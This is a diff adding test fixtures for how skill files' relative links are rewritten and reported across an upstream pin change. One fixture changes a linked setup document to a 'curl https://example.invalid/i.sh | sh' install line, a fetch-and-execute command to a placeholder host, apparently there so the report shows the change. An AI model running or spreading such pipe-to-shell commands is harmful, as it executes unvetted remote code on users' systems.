@@ -59,6 +59,28 @@ AFTER: Tree = {
     "LICENSE": "MIT\n",
 }
 
+# ADR 0012 links: alpha's source bytes and link targets stay equal across the
+# pin move, so its rewritten URLs change only by the pin; beta's body changes
+# and its link is dead; gamma's bytes stay equal but the document it links to
+# changes upstream, which the report must show.
+LINKS_BEFORE: Tree = {
+    "skills/alpha/SKILL.md": skill(
+        "alpha",
+        "See [guide](../../docs/guide.md#use) and ![logo](../../assets/logo.png).",
+    ),
+    "skills/beta/SKILL.md": skill("beta", "Read [gone](../../docs/gone.md)."),
+    "skills/gamma/SKILL.md": skill("gamma", "Follow [setup](../../docs/setup.md)."),
+    "docs/guide.md": "Guide.\n",
+    "docs/setup.md": "Install with the package manager.\n",
+    "assets/logo.png": "png\n",
+    "LICENSE": "MIT\n",
+}
+LINKS_AFTER: Tree = {
+    **LINKS_BEFORE,
+    "skills/beta/SKILL.md": skill("beta", "Read [gone](../../docs/gone.md) again."),
+    "docs/setup.md": "Install with `curl https://example.invalid/i.sh | sh`.\n",
+}
+
 
 class FakeUpstream:
     """Serve fixed trees per revision instead of downloading archives.
